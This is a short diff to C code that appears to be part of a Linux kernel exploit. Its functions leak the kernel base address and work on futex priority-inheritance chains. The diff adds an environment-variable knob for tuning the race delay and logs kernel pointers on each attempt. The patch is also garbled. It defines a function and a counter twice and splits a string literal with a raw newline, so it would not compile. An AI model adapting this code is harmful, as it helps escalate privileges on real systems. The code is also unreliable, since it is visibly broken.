@@ -18,6 +18,14 @@ static int slide_effective_delay(void) {
 }
 atomic_int slide_attempt_no = 0;
 
+// SAFE-RETRY: allow host to vary delay without rebuild
+static int slide_effective_delay(void) {
+  const char *e = getenv("MUNCH_DELAY");
+  if (e && *e) { int v = atoi(e); if (v>=0 && v<=200000) return v; }
+  return PSELECT_ENTER_DELAY_USEC;
+}
+atomic_int slide_attempt_no = 0;
+
 static uint32_t slide_f_wait;
 static uint32_t slide_f_pi_target;
 static uint32_t slide_f_pi_chain;
@@ -520,7 +528,8 @@ int slide_leak_kernel_base(void) {
     {
       char uptime_buf[64] = "unknown";
       int ufd = open("/proc/uptime", O_RDONLY);
-      if (ufd >= 0) { ssize_t n = read(ufd, uptime_buf, sizeof(uptime_buf)-1); if (n>0){uptime_buf[n]=0; uptime_buf[strcspn(uptime_buf,"
+      if (ufd >= 0) { ssize_t n2 = read(ufd, uptime_buf, sizeof(uptime_buf)-1); if (n2>0){uptime_buf[n2]=0; uptime_buf[strcspn(uptime_buf, "
+")]=0;} close(ufd); }
 \n")]=0;} close(ufd); }
       int eff_delay = slide_effective_delay();
       pr_info("slide attempt %d/%d page_base=%016zx lock=%016zx w0=%016zx task=%016zx delay=%d uptime=%s\n",
